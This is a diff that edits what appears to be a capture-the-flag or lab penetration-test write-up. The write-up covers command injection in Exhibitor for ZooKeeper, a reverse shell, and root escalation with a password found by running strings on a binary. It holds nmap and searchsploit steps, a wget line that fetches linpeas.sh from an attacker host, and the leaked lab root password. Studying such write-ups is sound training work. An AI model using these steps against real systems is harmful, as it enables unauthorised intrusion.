@@ -6,13 +6,23 @@
 * **Difficulty:** Intermediate
 - **Attack Summary:** Command injection on **Exhibitor for ZooKeeper v1.0** (`java.env script` field) via `$(<command>)` yielded a reverse shell as `charles`, and inspecting the root-owned `/usr/bin/password-store` binary with `strings` exposed the `root` password (`ClogKingpinInning731`) for privilege escalation via `su`. 
 ---
+## 2. Initial Access
 
-## 2. Reconnaissance & Enumeration
+- **Vulnerability Explanation:** Exhibitor for ZooKeeper v1.0 exposes an administrative interface where the `java.env script` field is vulnerable to OS command injection via `$(<command>)`, allowing arbitrary command execution on the host (`pelican`) as `charles`.
+- **Vulnerability Fix:** Restrict network access to the Exhibitor administrative interface, sanitize or avoid executing unsanitized user input in `java.env script`, and upgrade/patch affected components where applicable.
+- **Severity:** Critical
+- **Steps to reproduce the attack:** Ran a full TCP port scan with `nmap`, discovering Exhibitor redirecting to `http://192.168.x.98:8080/exhibitor/v1/ui/index.html`. Checked `searchsploit` for Exhibitor exploits, started a Netcat listener, and injected a reverse shell payload using `$(<command>)` in the `java.env script` field to gain a shell as `charles`.
 
-### 2.1. Port & Service Scan
+## 3. Service Enumeration
+
+| IP Address | Ports Open |
+| :--- | :--- |
+| `192.168.x.98` | TCP: 22, 139, 445, 631, 2181, 2222, 8080, 8081, 39605 |
+
 ```bash
 nmap -sV -sC -A -T4 --open -p- 192.168.x.98 -oN nmap-192.168.x.98.txt
 ```
+
 ```bash
 # Nmap 7.99 scan initiated Tue Oct 20 06:25:25 2026 as: /usr/lib/nmap/nmap --privileged -sV -sC -A -T4 --open -p- -oN nmap-192.168.x.98.txt 192.168.206.98
 Nmap scan report for 192.168.206.98
@@ -83,13 +93,8 @@ OS and Service detection performed. Please report any incorrect results at https
 # Nmap done at Tue Oct 20 06:26:05 2026 -- 1 IP address (1 host up) scanned in 40.60 seconds
 ```
 
-## 3. Initial Access (Foothold)
 
-### 3.1. Vulnerability Analysis
-Exhibitor for ZooKeeper v1.0 is vulnerable to command injection through the `java.env script` input, allowing arbitrary OS commands to be executed on the target host.
-
-
-### 3.2. Exploitation
+## 4. Initial Access - Command Injection to RCE
 First, searching for Exhibitor for ZooKeeper vulnerabilities with `searchsploit` reveals:
 ```bash
 searchsploit exhibitor
@@ -118,9 +123,9 @@ cat /home/charles/local.txt && whoami && id && hostname && ip addr show
 
 ---
 
-## 4. Privilege Escalation
+## 5. Privilege Escalation
 
-### 4.1. Local Enumeration
+### 5.1. Local Enumeration
 Download and run `linpeas.sh` on the target machine to perform local enumeration:
 ```bash
 wget http://<ATTACKER_IP>:<PORT>/linpeas.sh -O linpeas.sh
@@ -130,7 +135,7 @@ chmod +x linpeas.sh
 Running `linpeas.sh` reveals a process running as root: `/usr/bin/password-store`
 ![Root process password-store found via linpeas](./assets/5-password-store-process.png)
 
-### 4.2. Escalation Path
+### 5.2. Escalation Path
 Running `strings` on `/usr/bin/password-store` reveals the `root` password:
 
 ```bash
@@ -144,7 +149,7 @@ Switching to root and enter the password `ClogKingpinInning731`:
 
 ---
 
-## 5. Post-Exploitation & Remediation
+## 5. Post-Exploitation
 
 Proof.txt value:
 ```bash
